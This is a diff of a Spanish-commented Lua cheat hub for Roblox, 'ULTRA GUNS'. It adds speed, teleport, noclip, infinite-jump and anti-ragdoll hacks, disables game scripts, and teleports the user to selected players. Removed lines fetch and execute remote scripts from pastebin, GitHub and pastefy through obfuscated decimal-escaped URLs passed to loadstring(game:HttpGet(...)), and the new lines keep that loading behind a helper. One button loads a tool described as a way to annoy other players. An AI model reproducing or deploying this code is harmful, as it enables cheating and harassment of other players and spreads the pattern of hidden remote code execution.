+   if now - _scanT >= 0.1 then _scanT = now; scan(pos) end end
+  local function setBlock(h, on)
+   if h:GetStateEnabled(ST_R) == on then h:SetStateEnabled(ST_R, not on) end
+   if h:GetStateEnabled(ST_F) == on then h:SetStateEnabled(ST_F, not on) end end
+  local function protect(h)
+   setBlock(h, true)
+   _blocked = true
+   if badStates[h:GetState()] then h:ChangeState(Enum.HumanoidStateType.Running) end
+   if h.PlatformStand then h.PlatformStand = false end
+   if ev then
+    local now = os.clock()
+    if now - lastFire >= 0.1 then
+     lastFire = now
+     pcall(ev.FireServer, ev, false) end end end
+  _wsConnAR = workspace.DescendantAdded:Connect(function(obj)
+   if not _s1.AR or _arCfg.ConstantMode then return end
+   local isExp = obj:IsA("Explosion")
+   if not isExp and not obj:IsA("BasePart") then return end
+   if _arProtectUntil - tick() >= 2.5 then return end
+   local hrp = _aHRP
+   if not hrp or not hrp.Parent then return end
+   local myPos = hrp.Position
+   if _nearMelee and isInsideRing(myPos) then return end
+   if isExp then
+    if (obj.Position - myPos).Magnitude <= 35 then triggerProtection(2.5) end
+   else
+    local o = obj.Position - myPos
+    if o.X * o.X + o.Y * o.Y + o.Z * o.Z > 3600 then return end
+    local nm = obj.Name:lower()
+    local isProj = nm:find("rocket", 1, true) or nm:find("rpg", 1, true) or nm:find("missile", 1, true) or nm:find("ball", 1, true) or nm:find("rock", 1, true) or nm:find("prop", 1, true)
+    if obj.Anchored and not isProj then return end
+    task.defer(function()
+     if obj and obj.Parent and hrp and hrp.Parent then
+      local d = (obj.Position - hrp.Position).Magnitude
+      local sp = obj.AssemblyLinearVelocity.Magnitude
+      if d <= 25 and (isProj or sp >= 35) then triggerProtection(2.0) end end end) end end)
+  _c3 = _v3.Heartbeat:Connect(function()
+   if not _s1.AR then return end
+   local char = _v8.Character
+   if not char then return end
+   if char ~= _aChar or not _aH or not _aH.Parent or not _aHRP or not _aHRP.Parent then
+    _aChar = char
+    _aH = char:FindFirstChildOfClass("Humanoid")
+    _aHRP = char:FindFirstChild("HumanoidRootPart")
+    _blocked = false end
+   local hrp, h = _aHRP, _aH
+   if not hrp or not h then return end
+   if _arCfg.ConstantMode then protect(h) return end
+   local myPos = hrp.Position
+   refreshScan(myPos)
+   local allowNow = _nearMelee and isInsideRing(myPos) and not _nearPush
+   if _nearPush then triggerProtection(1.5) end
+   if not allowNow and badStates[h:GetState()] then triggerProtection(1.5) end
+   if not allowNow and tick() < _arProtectUntil then protect(h)
+   elseif _blocked then _blocked = false; setBlock(h, false) end end)
+  disableBadScripts(_v8.Character)
+  if _charAddedConn then _charAddedConn:Disconnect() end
+  _charAddedConn = _v8.CharacterAdded:Connect(function(char)
+   if _s1.AR then
+    for i = #_disabledScripts, 1, -1 do
+     local s = _disabledScripts[i]
+     if not s or not s.Parent then table.remove(_disabledScripts, i) end end
+    task.wait(1.5)
+    disableBadScripts(char) end end)
+ else
+  if _c3 then _c3:Disconnect(); _c3 = nil end
+  if _wsConnAR then _wsConnAR:Disconnect(); _wsConnAR = nil end
+  if _charAddedConn then _charAddedConn:Disconnect(); _charAddedConn = nil end
+  _arProtectUntil = 0
+  if _v8.Character then
+   local h = _v8.Character:FindFirstChildOfClass("Humanoid")
+   if h then
+    h:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, true)
+    h:SetStateEnabled(Enum.HumanoidStateType.FallingDown, true) end end
+  enableBadScripts() end end
 _c1=_v2.JumpRequest:Connect(function() if _s1.IJ and _v8.Character and _v8.Character:FindFirstChildOfClass("Humanoid") then _v8.Character.Humanoid:ChangeState(3) end end)
 local _cc, _ch, _chrp = nil, nil, nil
 _c2=_v3.Heartbeat:Connect(function(dt)
-    if not (_s1.WS.E or _s1.TP.E) then return end
-    local c=_v8.Character; if not c then return end
-    if c ~= _cc or not _ch or not _ch.Parent or not _chrp or not _chrp.Parent then
-        _cc=c; _ch=c:FindFirstChildOfClass("Humanoid"); _chrp=c:FindFirstChild("HumanoidRootPart") end
-    local h,hrp=_ch,_chrp
-    if h then
-        if _s1.WS.E and h.WalkSpeed~=_s1.WS.V then h.WalkSpeed=_s1.WS.V end
-        if _s1.TP.E and hrp and h.MoveDirection.Magnitude>0 then local dtC=dt>0.05 and 0.016 or dt; hrp.CFrame=hrp.CFrame+(h.MoveDirection*(_s1.TP.V*dtC*60)) end end end)
+ if not (_s1.WS.E or _s1.TP.E) then return end
+ local c=_v8.Character; if not c then return end
+ if c ~= _cc or not _ch or not _ch.Parent or not _chrp or not _chrp.Parent then
+  _cc=c; _ch=c:FindFirstChildOfClass("Humanoid"); _chrp=c:FindFirstChild("HumanoidRootPart") end
+ local h,hrp=_ch,_chrp
+ if h then
+  if _s1.WS.E and h.WalkSpeed~=_s1.WS.V then h.WalkSpeed=_s1.WS.V end
+  if _s1.TP.E and hrp and h.MoveDirection.Magnitude>0 then local dtC=dt>0.05 and 0.016 or dt; hrp.CFrame=hrp.CFrame+(h.MoveDirection*(_s1.TP.V*dtC*60)) end end end)
 _c4=_v3.Stepped:Connect(function() if _s1.NC and _v8.Character then for _,v in pairs(_v8.Character:GetChildren()) do if v:IsA("BasePart") and v.CanCollide then v.CanCollide=false end end end end)
-
 local function _f2() if _s1.ER.IT then return end; _s1.ER.IT=true; local c=_v8.Character; local hrp=c and c:FindFirstChild("HumanoidRootPart"); local hum=c and c:FindFirstChildOfClass("Humanoid"); if c and hrp and hum then for _,v in pairs(c:GetDescendants()) do if (v:IsA("Weld") or v:IsA("WeldConstraint") or v:IsA("ManualWeld")) and v.Part0 and v.Part1 and (not v.Part0:IsDescendantOf(c) or not v.Part1:IsDescendantOf(c)) then pcall(function() v:Destroy() end) end end; local oCF=hrp.CFrame; hrp.Velocity=Vector3.zero; pcall(function() c:PivotTo(oCF*CFrame.new(0,-_s1.ER.TD,0)) end); task.wait(_s1.ER.WT); pcall(function() c:PivotTo(oCF) end); hrp.Velocity=Vector3.zero; pcall(function() hum:ChangeState(Enum.HumanoidStateType.Running) end) end; _s1.ER.HC=0; task.wait(1.5); _s1.ER.IT=false end
 task.spawn(function() while _b1 do task.wait(0.5); if _s1.ER.HC>0 and (tick()-_s1.ER.LHT)>=_s1.ER.RT then _s1.ER.HC=0 end end end)
-
 local function _f3(c) if _c6 then _c6:Disconnect() end; if _c7 then _c7:Disconnect() end; local h=c:WaitForChild("Humanoid",5); if not h then return end; local lH=h.Health; _c6=h.HealthChanged:Connect(function(v) if not _s1.ER.E or _s1.ER.IT then lH=v return end; if v<lH then local tk=tick(); if tk-_s1.ER.LHT>_s1.ER.Db then _s1.ER.HC=_s1.ER.HC+1; _s1.ER.LHT=tk; if _s1.ER.HC>=_s1.ER.HT then _f2() end end end; lH=v end); _c7=h.StateChanged:Connect(function(_,nS) if _s1.ER.E and (nS==Enum.HumanoidStateType.Ragdoll or nS==Enum.HumanoidStateType.FallingDown) then _f2() end end) end
 _c5=_v8.CharacterAdded:Connect(_f3); if _v8.Character then task.spawn(_f3,_v8.Character) end
-
 local _g1=Instance.new("ScreenGui"); _g1.Name="MobileButtonsGuiUXG"; _g1.Parent=_v8:WaitForChild("PlayerGui"); _g1.ResetOnSpawn=false; _g1.ZIndexBehavior=Enum.ZIndexBehavior.Sibling; _g1.DisplayOrder=0
 local function _f4(t,p,c,cb) local b=Instance.new("TextButton"); b.Name="MB"; b.Size=UDim2.new(0,60,0,45); b.Position=p; b.BackgroundColor3=c; b.BackgroundTransparency=0.4; b.Text=t; b.TextColor3=Color3.fromRGB(255,255,255); b.Font=Enum.Font.GothamBold; b.TextSize=12; b.AutoButtonColor=false; b.Parent=_g1; Instance.new("UICorner",b).CornerRadius=UDim.new(0,8); b.MouseButton1Click:Connect(cb); return b end
 -- ===== DRAG CON CLAMP (BOTÓN DASH) =====
 local _dragMoved = false
 local function _getPA()
-    local pa = _g1.AbsoluteSize
-    local cam = workspace.CurrentCamera
-    if (pa.X <= 0 or pa.Y <= 0) and cam then pa = cam.ViewportSize end
-    return pa end
+ local pa = _g1.AbsoluteSize
+ local cam = workspace.CurrentCamera
+ if (pa.X <= 0 or pa.Y <= 0) and cam then pa = cam.ViewportSize end
+ return pa end
 local function _f6(b)
-    local dr,ei,pi,pb=false,nil,nil,nil
-    b.InputBegan:Connect(function(i)
-        _dragMoved=false
-        if (i.UserInputType==Enum.UserInputType.MouseButton1 or i.UserInputType==Enum.UserInputType.Touch) and _s1.MB.D then
-            dr,pi,pb=true,i.Position,b.Position
-            i.Changed:Connect(function() if i.UserInputState==Enum.UserInputState.End then dr=false end end) end end)
-    b.InputChanged:Connect(function(i) if i.UserInputType==Enum.UserInputType.MouseMovement or i.UserInputType==Enum.UserInputType.Touch then ei=i end end)
-    _c9=_v2.InputChanged:Connect(function(i)
-        if i==ei and dr and _s1.MB.D then
-            local d=i.Position-pi
-            if d.Magnitude>5 then _dragMoved=true end
-            local pa=_getPA()
-            local bs=b.AbsoluteSize
-            local nx=math.clamp(pb.X.Scale*pa.X+pb.X.Offset+d.X,0,math.max(0,pa.X-bs.X))
-            local ny=math.clamp(pb.Y.Scale*pa.Y+pb.Y.Offset+d.Y,0,math.max(0,pa.Y-bs.Y))
-            if pa.X>0 and pa.Y>0 then b.Position=UDim2.new(nx/pa.X,0,ny/pa.Y,0) end end end) end
-
+ local dr,ei,pi,pb=false,nil,nil,nil
+ b.InputBegan:Connect(function(i)
+  _dragMoved=false
+  if (i.UserInputType==Enum.UserInputType.MouseButton1 or i.UserInputType==Enum.UserInputType.Touch) and _s1.MB.D then
+   dr,pi,pb=true,i.Position,b.Position
+   i.Changed:Connect(function() if i.UserInputState==Enum.UserInputState.End then dr=false end end) end end)
+ b.InputChanged:Connect(function(i) if i.UserInputType==Enum.UserInputType.MouseMovement or i.UserInputType==Enum.UserInputType.Touch then ei=i end end)
+ _c9=_v2.InputChanged:Connect(function(i)
+  if i==ei and dr and _s1.MB.D then
+   local d=i.Position-pi
+   if d.Magnitude>5 then _dragMoved=true end
+   local pa=_getPA()
+   local bs=b.AbsoluteSize
+   local nx=math.clamp(pb.X.Scale*pa.X+pb.X.Offset+d.X,0,math.max(0,pa.X-bs.X))
+   local ny=math.clamp(pb.Y.Scale*pa.Y+pb.Y.Offset+d.Y,0,math.max(0,pa.Y-bs.Y))
+   if pa.X>0 and pa.Y>0 then b.Position=UDim2.new(nx/pa.X,0,ny/pa.Y,0) end end end) end
 -- ===== DASH (BOTÓN + TOGGLE + TECLA) =====
 local _btn1, _tgDash
 local function _setDash(s, fromUI)
-    _s1.TP.E = s
-    if _btn1 then
-        _btn1.Text = s and "DASH\nON" or "DASH\nOFF"
-        _btn1.BackgroundColor3 = s and Color3.fromRGB(37,122,247) or Color3.fromRGB(100,100,100) end
-    if _tgDash and not fromUI then pcall(function() _tgDash:Set(s) end) end end
+ _s1.TP.E = s
+ if _btn1 then
+  _btn1.Text = s and "DASH\nON" or "DASH\nOFF"
+  _btn1.BackgroundColor3 = s and Color3.fromRGB(37,122,247) or Color3.fromRGB(100,100,100) end
+ if _tgDash and not fromUI then pcall(function() _tgDash:Set(s) end) end end
 _btn1=_f4("DASH\nOFF",UDim2.fromScale(0.72,0.04),Color3.fromRGB(100,100,100),function()
-    if _dragMoved then _dragMoved=false return end
-    _setDash(not _s1.TP.E) end)
+ if _dragMoved then _dragMoved=false return end
+ _setDash(not _s1.TP.E) end)
 _f6(_btn1)
-
 -- ===== RESET (BOTÓN + TECLA) =====
 local _lastReset = 0
 local function _resetChar()
-    if tick() - _lastReset < 0.5 then return end
-    _lastReset = tick()
-    if _v8.Character then
-        local h = _v8.Character:FindFirstChildOfClass("Humanoid")
-        if h then h.Health=0 h:ChangeState(Enum.HumanoidStateType.Dead) end
-        _v8.Character:BreakJoints() end end
-
+ if tick() - _lastReset < 0.5 then return end
+ _lastReset = tick()
+ if _v8.Character then
+  local h = _v8.Character:FindFirstChildOfClass("Humanoid")
+  if h then h.Health=0 h:ChangeState(Enum.HumanoidStateType.Dead) end
+  _v8.Character:BreakJoints() end end
 -- ===== ATAJOS DE TECLADO (PC) =====
 local function _setKey(slot, k)
-    if type(k) ~= "string" then return end
-    local ok, kc = pcall(function() return Enum.KeyCode[k] end)
-    if ok and kc then _s1.KB[slot] = k end end
+ if type(k) ~= "string" then return end
+ local ok, kc = pcall(function() return Enum.KeyCode[k] end)
+ if ok and kc then _s1.KB[slot] = k end end
 _extra[#_extra+1]=_v2.InputBegan:Connect(function(input, gp)
-    if gp or not _b1 then return end
-    if input.UserInputType ~= Enum.UserInputType.Keyboard then return end
-    local k = input.KeyCode
-    if k == Enum.KeyCode[_s1.KB.D] then
-        _setDash(not _s1.TP.E)
-    elseif k == Enum.KeyCode[_s1.KB.R] then
-        _resetChar() end end)
--- CREACIÓN DE VENTANA (WINDUI)
--- ==========================================
+ if gp or not _b1 then return end
+ if input.UserInputType ~= Enum.UserInputType.Keyboard then return end
+ local k = input.KeyCode
+ if k == Enum.KeyCode[_s1.KB.D] then
+  _setDash(not _s1.TP.E)
+ elseif k == Enum.KeyCode[_s1.KB.R] then
+  _resetChar() end end)
 local _w1=_v9:CreateWindow({
-    Title=HUB_NAME,
-    Author="by jake_CF",
-    Folder="UltraXHub",
-    Accent=Color3.fromRGB(255,255,0),
-    Transparent=true,
-    Theme="Amber",
-    BackgroundImageTransparency=1,
-    Size=UDim2.fromOffset(580,460),
-    Resizable=true,
-    HideSearchBar=true,
-    ScrollBarEnabled=false,
-    OpenButton={
-        Title="☢️ ULTRA GUNS",
-        CornerRadius=UDim.new(1,0),
-        StrokeThickness=2,
-        Enabled=true,
-        Draggable=true,
-        Scale=0.8,
-        Color=ColorSequence.new(Color3.fromHex("#ffff00"),Color3.fromHex("#ffff00"))
-    }
+ Title=HUB_NAME,
+ Author="by jake_CF",
+ Folder="UltraXHub",
+ Accent=Color3.fromRGB(255,255,0),
+ Transparent=true,
+ Theme="Amber",
+ BackgroundImageTransparency=1,
+ Size=UDim2.fromOffset(580,460),
+ Resizable=true,
+ HideSearchBar=true,
+ ScrollBarEnabled=false,
+ OpenButton={
+  Title="☢️ ULTRA GUNS",
+  CornerRadius=UDim.new(1,0),
+  StrokeThickness=2,
+  Enabled=true,
+  Draggable=true,
+  Scale=0.8,
+  Color=ColorSequence.new(Color3.fromHex("#ffff00"),Color3.fromHex("#ffff00"))
+ }
 })
 _w1:SetToggleKey(Enum.KeyCode[_s1.UI.K])
--- CALLBACKS DE LOS TAGS
--- ==========================================
 local function _onDefensasClick()
-loadstring(game:HttpGet("\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\49\90\67\113\70\68\97\70"))() end
+_ld(_L.def) end
 local function _onExtensionesClick()
-loadstring(game:HttpGet("\104\116\116\112\115\58\47\47\114\97\119\46\103\105\116\104\117\98\117\115\101\114\99\111\110\116\101\110\116\46\99\111\109\47\55\121\100\55\47\72\117\98\47\114\101\102\115\47\104\101\97\100\115\47\66\114\97\110\99\104\47\71\85\73\83\47\69\109\111\116\101\115\46\108\117\97"))() end
--- Etiquetas visuales
+_ld(_L.emo) end
 _w1:Tag({
-    Title = "Defensas",
-    Icon = "solar:shield-bold",
-    Color = Color3.fromHex("#696969"),
-    Border = true
+ Title = "Defensas",
+ Icon = "solar:shield-bold",
+ Color = Color3.fromHex("#696969"),
+ Border = true
 })
-
 _w1:Tag({
-    Title = "Cargar emotes",
-    Icon = "lucide:panda",
-    Color = Color3.fromRGB(255,165,0),
-    Border = true
+ Title = "Cargar emotes",
+ Icon = "lucide:panda",
+ Color = Color3.fromRGB(255,165,0),
+ Border = true
 })
--- HACER LOS TAGS CLICKEABLES (con hover + touch + pointer)
--- ==========================================
 task.spawn(function()
-    task.wait(0.1)
-    if not _b1 then return end
-    local uiContainer = _myGui() or GetSecureContainer()
-    local _handlers = {
-        ["defensas"]      = _onDefensasClick,
-        ["cargar emotes"] = _onExtensionesClick   -- ← ahora coincide con el Title
-    }
-    local _found = {}
-
-    for _, obj in ipairs(uiContainer:GetDescendants()) do
-        if obj:IsA("TextLabel") or obj:IsA("TextButton") then
-            local txt = string.lower(tostring(obj.Text or ""))
-            local cb = _handlers[txt]
-            if cb and not _found[txt] then
-                _found[txt] = true
-
-                -- Buscar el contenedor padre clickeable (Tag base)
-                local clickTarget = obj
-                local parentBtn = obj:FindFirstAncestorWhichIsA("TextButton")
-                                  or obj:FindFirstAncestorWhichIsA("ImageButton")
-                if parentBtn then clickTarget = parentBtn end
-
-                clickTarget.Active = true
-                clickTarget.Selectable = true
-
-                -- 🖱️ Detección de clic (mouse + táctil)
-                clickTarget.InputBegan:Connect(function(input)
-                    if input.UserInputType == Enum.UserInputType.MouseButton1
-                    or input.UserInputType == Enum.UserInputType.Touch then
-                        pcall(cb) end end)
-
-                -- ✨ Efecto hover (cambio de color suave)
-                local origColor = obj.TextColor3
-                local hoverColor = Color3.fromRGB(255, 255, 100)
-
-                clickTarget.MouseEnter:Connect(function()
-                    obj.TextColor3 = hoverColor end)
-                clickTarget.MouseLeave:Connect(function()
-                    obj.TextColor3 = origColor end) end end end
-
-    if not (_found["defensas"] and _found["cargar emotes"]) then
-        warn("[HsHub] No se pudieron enlazar todos los tags como botones. Verifica que existan en el UI.") end end)
---rainbow borde corregido--
-task.spawn(function()
-    local uiContainer = GetSecureContainer()
-    local targetStroke = nil
--- Bucle de reintento: busca por un máximo de 10 segundos en vez de esperar solo 3
-    local intentos = 0
-    while intentos < 20 and not targetStroke and _b1 do
-        for _, obj in ipairs(uiContainer:GetDescendants()) do
-            -- Buscamos solo "ULTRA GUNS" para evitar fallos con el emoji
-            if (obj:IsA("TextLabel") or obj:IsA("TextButton")) and string.find(obj.Text, "ULTRA GUNS") then
-                local currentLayer = obj
-                for i = 1, 4 do
-                    if currentLayer then
-                        -- CORRECCIÓN AQUÍ: FindFirstChildWhichIsA(..., true) busca en TODOS los descendientes, no solo hijos directos
-                        local stroke = currentLayer:FindFirstChildWhichIsA("UIStroke", true)
-                        if stroke then
-                            targetStroke = stroke
-                            break end
-                        currentLayer = currentLayer.Parent end end
-                if targetStroke then break end end end
-        
-        if not targetStroke then
-            intentos = intentos + 1
-            task.wait(0.5) end end
-
-    if targetStroke and _b1 then
-        local colorYellow = Color3.fromRGB(255, 255, 0)
-        local colorBlack = Color3.fromRGB(0, 0, 0)
-
-        local _rbAcc = 0
-        _c8 = _v3.Heartbeat:Connect(function(dt)
-            if not _b1 or not targetStroke.Parent then
-                if _c8 then _c8:Disconnect(); _c8 = nil end
-                return end
-            _rbAcc = _rbAcc + dt
-            if _rbAcc < 0.05 then return end
-            _rbAcc = 0
-            local pp = targetStroke.Parent
-            if pp:IsA("GuiObject") and not pp.Visible then return end
-            local alpha = (math.sin(tick() * 3) + 1) / 2
-            targetStroke.Color = colorYellow:Lerp(colorBlack, alpha) end)
-    elseif _b1 then
-        warn("[Hub] Error: No se pudo encontrar el contorno del OpenButton. Revisa si el botón se creó correctamente.") end end)
-
--- PESTAÑAS Y FUNCIONES COMPLETAS
--- ==========================================
+ task.wait(0.1)
+ if not _b1 then return end
+ local uiContainer = _myGui() or GetSecureContainer()
+ local _handlers = {
+  ["defensas"]      = _onDefensasClick,
+  ["cargar emotes"] = _onExtensionesClick   -- ← ahora coincide con el Title
+ }
+ local _found = {}
+ for _, obj in ipairs(uiContainer:GetDescendants()) do
+  if obj:IsA("TextLabel") or obj:IsA("TextButton") then
+   local txt = string.lower(tostring(obj.Text or ""))
+   local cb = _handlers[txt]
+   if cb and not _found[txt] then
+    _found[txt] = true
+    local clickTarget = obj
+    local parentBtn = obj:FindFirstAncestorWhichIsA("TextButton")
+        or obj:FindFirstAncestorWhichIsA("ImageButton")
+    if parentBtn then clickTarget = parentBtn end
+    clickTarget.Active = true
+    clickTarget.Selectable = true
+    clickTarget.InputBegan:Connect(function(input)
+     if input.UserInputType == Enum.UserInputType.MouseButton1
+     or input.UserInputType == Enum.UserInputType.Touch then
+      pcall(cb) end end)
+    local origColor = obj.TextColor3
+    local hoverColor = Color3.fromRGB(255, 255, 100)
+    clickTarget.MouseEnter:Connect(function()
+     obj.TextColor3 = hoverColor end)
+    clickTarget.MouseLeave:Connect(function()
+     obj.TextColor3 = origColor end) end end end
+ if not (_found["defensas"] and _found["cargar emotes"]) then
+  warn("[HsHub] No se pudieron enlazar todos los tags como botones. Verifica que existan en el UI.") end end)
+-- ===== PESTAÑA MOVILIDAD =====
 local _tb1=_w1:Tab({Title="Movilidad",Icon="solar:running-bold"})
-
-local _initWS = false
-_tb1:Input({
-    Title="Walk Speed",
-    Desc="Modifica tu velocidad de movimiento",
-    Placeholder="En defecto 16",
-    Value=(_mvOn and _s1.WS.V ~= 16) and tostring(_s1.WS.V) or nil,
-    Callback=function(t)
-        local v=tonumber(t)
-        if v then
-            _s1.WS.V=v
-        else
-            _s1.WS.V=16
-            if _initWS then
-                _notif("Ajuste automático", "Velocidad restaurada a 16 por defecto.", 3) end end
-        _initWS = true end
-})
-
-_tb1:Toggle({Title="Loop Speed",Desc="Mantiene la velocidad constante",Value=_s1.WS.E,Callback=function(s) _s1.WS.E=s; if not s and _v8 and _v8.Character then local h=_v8.Character:FindFirstChildOfClass("Humanoid") if h then h.WalkSpeed=16 end end end})
-
-local _initTP = false
-_tb1:Input({
-    Title="TP Walk",
-    Desc="Distancia de teletransporte por paso",
-    Placeholder="En defecto 1",
-    Value=(_mvOn and _s1.TP.V ~= 1) and tostring(_s1.TP.V) or nil,
-    Callback=function(t)
-        local v=tonumber(t)
-        if v then
-            _s1.TP.V=v
-        else
-            _s1.TP.V=1
-            if _initTP then
-                _notif("Ajuste automático", "TP Walk restaurado a 1 por defecto.", 3) end end
-        _initTP = true end
-})
-
+local function _numIn(title,desc,def,val,nm,set,pos)
+ local init=false
+ _tb1:Input({Title=title,Desc=desc,Placeholder="En defecto "..def,Value=val,Callback=function(t)
+  local v=tonumber(t)
+  if v and (not pos or v>0) then set(v)
+  else set(def); if init then _notif("Ajuste automático",nm..def.." por defecto.",3) end end
+  init=true end}) end
+_numIn("Walk Speed","Modifica tu velocidad de movimiento",_DEF.WS,(_mvOn and _s1.WS.V~=_DEF.WS) and tostring(_s1.WS.V) or nil,"Velocidad restaurada a ",function(v) _s1.WS.V=v end)
+_tb1:Toggle({Title="Loop Speed",Desc="Mantiene la velocidad constante",Value=_s1.WS.E,Callback=function(s) _s1.WS.E=s; if not s and _v8 and _v8.Character then local h=_v8.Character:FindFirstChildOfClass("Humanoid") if h then h.WalkSpeed=_DEF.WS end end end})
+_numIn("TP Walk","Distancia de teletransporte por paso",_DEF.TP,(_mvOn and _s1.TP.V~=_DEF.TP) and tostring(_s1.TP.V) or nil,"TP Walk restaurado a ",function(v) _s1.TP.V=v end)
 _tgDash=_tb1:Toggle({Title="Loop TP Walk",Desc="Avanza ignorando colisiones (Dash)",Value=_s1.TP.E,Callback=function(s) _setDash(s,true) end})
-
 _tb1:Toggle({Title="Anti-Ragdoll",Desc="Evita que tu personaje se caiga o tropiece (No hay daño de caída)",Value=_s1.AR,Callback=_f1})
-
 _tb1:Toggle({Title="📍 Anclar Ring",Desc="Activa para usar tu posición actual como centro del ring",Value=_arCfg.Anchored,Callback=function(s)
-    _arCfg.Anchored = s
-    if s then
-        if _v8.Character then
-            local hrp = _v8.Character:FindFirstChild("HumanoidRootPart")
-            if hrp then
-                _arCfg.RingCenter = hrp.Position
-                _notif("Anti-Ragdoll", "Ring anclado a tu posición actual.", 3) end end
-    else
-        _arCfg.RingCenter = Vector3.new(0, 5, 0)
-        _notif("Anti-Ragdoll", "Ring desanclado (Centro restaurado).", 3) end end})
-
-local _initRad = false
-_tb1:Input({Title="Radio del Ring",Desc="Distancia del centro a la que te proteges",Placeholder="En defecto 30",Value=tostring(_arCfg.RingRadius),Callback=function(t)
-    local v = tonumber(t)
-    if v and v > 0 then
-        _arCfg.RingRadius = v
-    else
-        _arCfg.RingRadius = 30
-        if _initRad then
-            _notif("Ajuste automático", "Radio del Ring restaurado a 30 por defecto.", 3) end end
-    _initRad = true end})
-
+ _arCfg.Anchored = s
+ if s then
+  if _v8.Character then
+   local hrp = _v8.Character:FindFirstChild("HumanoidRootPart")
+   if hrp then
+    _arCfg.RingCenter = hrp.Position
+    _notif("Anti-Ragdoll", "Ring anclado a tu posición actual.", 3) end end
+ else
+  _arCfg.RingCenter = Vector3.new(0, 5, 0)
+  _notif("Anti-Ragdoll", "Ring desanclado (Centro restaurado).", 3) end end})
+_numIn("Radio del Ring","Distancia del centro a la que te proteges",_DEF.RAD,tostring(_arCfg.RingRadius),"Radio del Ring restaurado a ",function(v) _arCfg.RingRadius=v end,true)
 _tb1:Toggle({Title="Anti-Ragdoll Constante",Desc="Desactiva el Ring y protege siempre (Útil para otros juegos)",Value=_arCfg.ConstantMode,Callback=function(s) _arCfg.ConstantMode = s end})
-
 _tb1:Toggle({Title="Escape Ragdoll",Desc="Te libera automáticamente de del cooldonw o que te papen",Value=_s1.ER.E,Callback=function(s) _s1.ER.E=s end})
 _tb1:Toggle({Title="Infinite Jump",Desc="Te permite saltar en el aire sin límites",Value=_s1.IJ,Callback=function(s) _s1.IJ=s end})
 _tb1:Toggle({Title="Noclip",Desc="Atraviesa paredes como si fueras un fantasma",Value=_s1.NC,Callback=function(s) _s1.NC=s; if not s and _v8.Character then for _,v in pairs(_v8.Character:GetChildren()) do if v:IsA("BasePart") and v.Name~="HumanoidRootPart" then v.CanCollide=true end end end end})
 -- ===== RESTAURAR MOVILIDAD GUARDADA =====
 local function _mvApply()
-    if not _mvOn then return end
-    if _s1.TP.E then _setDash(true, true) end
-    if _s1.AR then _f1(true) end end
+ if not _mvOn then return end
+ if _s1.TP.E then _setDash(true, true) end
+ if _s1.AR then _f1(true) end end
 _mvApply()
-
 local _tb2=_w1:Tab({Title="Teletransportador",Icon="solar:map-point-bold"})
 _tb2:Button({Title="Reset Character",Desc="Reinicia tu personaje sin bugs",Color=Color3.fromRGB(46,204,113),Justify="Center",Callback=function() _resetChar() end})
 -- ===== DROPDOWN TELEPORT (NOMBRE + APODO, ACTUALIZACIÓN INSTANTÁNEA) =====
 local _dpSel, _dpBusy, _dpT = nil, false, 0
 local function _f5() local l={}; for _,p in pairs(_v1:GetPlayers()) do if p~=_v8 then table.insert(l,p.Name.."| "..p.DisplayName) end end; table.sort(l); return l end
 local _dp1=_tb2:Dropdown({Title="Select Player",Desc="Elige a un jugador de la lista (Se actualiza al instante)",Values=_f5(),AllowNone=true,Callback=function(sel)
-    if _dpBusy or tick() - _dpT < 0.5 then return end
-    local n = type(sel)=="table" and (sel.Title or sel.Name or sel[1]) or sel
-    if type(n)=="string" then _dpSel = n:match("^(.-)%s*|") or n else _dpSel = nil end end})
+ if _dpBusy or tick() - _dpT < 0.5 then return end
+ local n = type(sel)=="table" and (sel.Title or sel.Name or sel[1]) or sel
+ if type(n)=="string" then _dpSel = n:match("^(.-)%s*|") or n else _dpSel = nil end end})
 local function _refDP()
-    if not _b1 then return end
-    _dpBusy = true; _dpT = tick()
-    pcall(function() _dp1:Refresh(_f5()) end)
-    local p = _dpSel and _v1:FindFirstChild(_dpSel)
-    if not p then _dpSel = nil end
-    pcall(function() _dp1:Select(p and (p.Name.."| "..p.DisplayName) or nil) end)
-    task.wait(0.1); _dpBusy = false; _dpT = tick() end
+ if not _b1 then return end
+ _dpBusy = true; _dpT = tick()
+ pcall(function() _dp1:Refresh(_f5()) end)
+ local p = _dpSel and _v1:FindFirstChild(_dpSel)
+ if not p then _dpSel = nil end
+ pcall(function() _dp1:Select(p and (p.Name.."| "..p.DisplayName) or nil) end)
+ task.wait(0.1); _dpBusy = false; _dpT = tick() end
 local _dpPend = false
 local function _dpSched()
-    if _dpPend then return end
-    _dpPend = true
-    task.delay(0.3, function() _dpPend = false; _refDP() end) end
+ if _dpPend then return end
+ _dpPend = true
+ task.delay(0.3, function() _dpPend = false; _refDP() end) end
 _extra[#_extra+1]=_v1.PlayerAdded:Connect(_dpSched)
 _extra[#_extra+1]=_v1.PlayerRemoving:Connect(_dpSched)
 _tb2:Button({Title="Teleport to Selected",Desc="Viaja seguro en mapas gigantes",Color=Color3.fromRGB(37,122,247),Justify="Center",Callback=function() local tg=_v1:FindFirstChild(_dpSel or ""); if tg and tg.Character and tg.Character:FindFirstChild("HumanoidRootPart") and _v8.Character and _v8.Character:FindFirstChild("HumanoidRootPart") then local hrp=_v8.Character.HumanoidRootPart; hrp.Anchored=true; _v8.Character:PivotTo(tg.Character.HumanoidRootPart.CFrame*CFrame.new(0,3,3)); task.delay(0.6,function() if hrp then hrp.Anchored=false end end) end end})
 _tb2:Divider()
-_tb2:Button({Title="🌀 abrir portalius",Desc="con esto puedes ir a dónde quieras literalmente el poder de portales🌀",Color=Color3.fromRGB(255,215,0),Justify="Center",Callback=function() loadstring(game:HttpGet("\104\116\116\112\115\58\47\47\112\97\115\116\101\102\121\46\97\112\112\47\100\88\84\113\113\72\48\84\47\114\97\119"))() end})
+_tb2:Button({Title="🌀 abrir portalius",Desc="con esto puedes ir a dónde quieras literalmente el poder de portales🌀",Color=Color3.fromRGB(255,215,0),Justify="Center",Callback=function() _ld(_L.por) end})
 _tb2:Button({Title="⚙️ abrir Fusion bangs v8",Desc="sirve para farmear o también una alternativa de bang para molestar 😹☝️",Color=Color3.fromRGB(0,128,255),Justify="Center",Callback = function()
